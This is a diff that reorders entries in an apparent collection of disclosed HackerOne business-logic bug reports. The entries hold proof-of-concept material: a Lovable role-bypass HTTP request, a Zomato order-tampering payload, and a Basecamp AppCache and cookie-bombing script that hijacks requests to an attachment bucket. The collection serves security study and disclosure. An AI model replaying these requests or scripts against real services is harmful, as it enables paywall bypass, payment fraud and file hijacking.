@@ -878,6 +878,31 @@ Match: "blocked":true
 Replace: "blocked":false
 ```
 
+## #3591764 Business Logic Bypass Allows Setting “Read Access” Role Without Pro Plan Subscription — lovable-vdp — - — Business Logic Errors
+Source: `hackerone/reports/2026/3591764.md` (https://hackerone.com/reports/3591764)
+
+```
+POST /projects/Project-ID/magic-codes HTTP/2
+Host: api.lovable.dev
+Cookie: [Your-Cookie]
+User-Agent: []
+Accept: */*
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Referer: https://lovable.dev/
+Authorization: Bearer [Your-Authorization-Header]
+Content-Type: application/json
+Content-Length: 23
+Origin: https://lovable.dev
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-site
+Priority: u=0
+Te: trailers
+
+{"access_level":"read"}
+```
+
 ## #403783 [www.zomato.com] Tampering with Order Quantity and paying less amount then actual amount, leads to business loss — eternal — - — Business Logic Errors
 Source: `hackerone/reports/2018/403783.md` (https://hackerone.com/reports/403783)
 
@@ -930,31 +955,6 @@ Cookie: <redacted>
 Connection: close
 
 case=makeonlineorder&res_id=█████████&order={"charges":[{"item_name":"Delivery Charge","total_cost":10,"type":"charge","unit_cost":0,"quantity":0,"comment":null,"groups":[],"item_id":0,"mrp_item":0,"tax_inclusive":0,"tags":"","tax_id":0,"id":96623,"display_cost":"â¹10"}],"taxes":[{"item_name":"Taxes","total_cost":0.6,"type":"tax","unit_cost":0,"quantity":0,"comment":null,"groups":[],"item_id":0,"mrp_item":0,"tax_inclusive":0,"tags":"","tax_id":0,"id":0,"display_cost":"â¹0.60"}],"subtotal2":[{"item_name":"Subtotal","total_cost":12,"type":"subtotal2","unit_cost":0,"quantity":0,"comment":null,"groups":[],"item_id":0,"mrp_item":0,"tax_inclusive":0,"tags":"","tax_id":0,"id":0,"display_cost":"â¹12.00"}],"total":[{"item_name":"Grand Total","total_cost":"22.60","type":"total","unit_cost":0,"qua
-```
-
-## #3591764 Business Logic Bypass Allows Setting “Read Access” Role Without Pro Plan Subscription — lovable-vdp — - — Business Logic Errors
-Source: `hackerone/reports/2026/3591764.md` (https://hackerone.com/reports/3591764)
-
-```
-POST /projects/Project-ID/magic-codes HTTP/2
-Host: api.lovable.dev
-Cookie: [Your-Cookie]
-User-Agent: []
-Accept: */*
-Accept-Language: en-US,en;q=0.5
-Accept-Encoding: gzip, deflate, br
-Referer: https://lovable.dev/
-Authorization: Bearer [Your-Authorization-Header]
-Content-Type: application/json
-Content-Length: 23
-Origin: https://lovable.dev
-Sec-Fetch-Dest: empty
-Sec-Fetch-Mode: cors
-Sec-Fetch-Site: same-site
-Priority: u=0
-Te: trailers
-
-{"access_level":"read"}
 ```
 
 ## #3426839 Unlimited Reuse of Coupon Code Allows Free Shipping on All Orders on ██████████ — aws_vdp — - — Business Logic Errors
@@ -1037,35 +1037,6 @@ Example payload:
 }
 ```
 
-## #403602 Attachments may be hijacked via AppCache+CookieBombing trick (bc3_production_blobs bucket) — basecamp — - — Business Logic Errors
-Source: `hackerone/reports/2020/403602.md` (https://hackerone.com/reports/403602)
-
-```
-<html manifest="[manifest_url]">
-This is the test page for a PoC. Now if you send any request in this bucket it will be hijacked.
-<script>
-setTimeout(function(){
-for(var i = 1e3; i>0; i--){document.cookie = i + '=' + Array(4e3).join('0') + '; path=/'};
-}, 3000);
-</script>
-</html>
-```
-
-```
-CACHE MANIFEST 
-
-FALLBACK:
-/bc3_production_blobs/ [fallback_url]
-```
-
-```
-<html>
-<script>
-alert('Your request to the page '+location.href+' is hijacked!');
-</script>
-</html>
-```
-
 ## #1991376 the domain is truck-admin.eu-east-1.indriverapp.com and Enter the management system of the blasting mobile phone verification code — indrive — - — Business Logic Errors
 Source: `hackerone/reports/2023/1991376.md` (https://hackerone.com/reports/1991376)
 
@@ -1112,6 +1083,35 @@ Accept-Encoding: gzip, deflate
 Accept-Language: zh-CN,zh;q=0.9
 
 {"phone":"██████","code":"1234"}
+```
+
+## #403602 Attachments may be hijacked via AppCache+CookieBombing trick (bc3_production_blobs bucket) — basecamp — - — Business Logic Errors
+Source: `hackerone/reports/2020/403602.md` (https://hackerone.com/reports/403602)
+
+```
+<html manifest="[manifest_url]">
+This is the test page for a PoC. Now if you send any request in this bucket it will be hijacked.
+<script>
+setTimeout(function(){
+for(var i = 1e3; i>0; i--){document.cookie = i + '=' + Array(4e3).join('0') + '; path=/'};
+}, 3000);
+</script>
+</html>
+```
+
+```
+CACHE MANIFEST 
+
+FALLBACK:
+/bc3_production_blobs/ [fallback_url]
+```
+
+```
+<html>
+<script>
+alert('Your request to the page '+location.href+' is hijacked!');
+</script>
+</html>
 ```
 
 ## #637267 Payment method token being sent to 3rd party analytics service — upserve — - — Business Logic Errors
